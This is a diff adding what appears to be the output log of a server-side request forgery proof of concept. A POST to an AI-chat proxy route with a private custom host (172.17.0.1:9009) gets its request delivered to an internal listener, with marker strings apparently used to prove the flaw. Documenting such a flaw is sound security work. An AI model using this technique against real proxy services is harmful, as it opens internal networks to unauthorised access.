@@ -1,0 +1,21 @@
+=== VULNERABLE ROUTE: POST /v1/proxy/openai/chat/completions with private custom host 172.17.0.1:9009 ===
+{"internal_secret": "INTERNAL-ONLY-MARKER", "path": "/openai/chat/completions"}
+HTTP=200
+--- request received by internal listener ---
+{
+  "method": "POST",
+  "path": "/openai/chat/completions",
+  "headers": {
+    "host": "172.17.0.1:9009",
+    "connection": "keep-alive",
+    "content-type": "application/json",
+    "authorization": "Bearer undefined",
+    "accept": "*/*",
+    "user-agent": "curl/8.5.0",
+    "accept-language": "*",
+    "sec-fetch-mode": "cors",
+    "accept-encoding": "gzip, deflate",
+    "content-length": "72"
+  },
+  "body": "{\"model\":\"gpt-4o\",\"messages\":[{\"role\":\"user\",\"content\":\"SSRF-PROOF-A\"}]}"
+}
